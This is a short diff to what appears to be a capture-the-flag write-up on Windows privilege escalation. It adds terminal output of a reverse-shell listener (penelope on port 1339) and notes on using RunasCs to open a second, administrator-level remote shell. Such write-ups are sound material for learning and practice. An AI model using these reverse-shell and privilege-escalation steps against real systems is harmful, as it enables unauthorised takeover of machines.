@@ -382,7 +382,9 @@ PS C:\ProgramData>
 Ill use this `--add-admin` option to make my current user an admin
 
 ```python
-
+❯❯❯ penelope -p 1339         
+[+] Listening for reverse shells on 0.0.0.0:1339 -> 127.0.0.1 • 192.168.86.128 • 10.10.14.183
+➤  🏠 Main Menu (m) 💀 Payloads (p) 🔄 Clear (Ctrl-L) 🚫 Quit (q/Ctrl-C)
 ```
 
 ```python
@@ -441,5 +443,7 @@ SeDelegateSessionUserImpersonatePrivilege Obtain an impersonation token for anot
 PS C:\WINDOWS\system32> 
 ```
 
-Now i am an Admin
+First ill start another listener on port 1339
+
+Then ill send another connection from RunasCs to get another shell (my current shell wont inherit the admin privs since its already active so i need to spawn another)
 
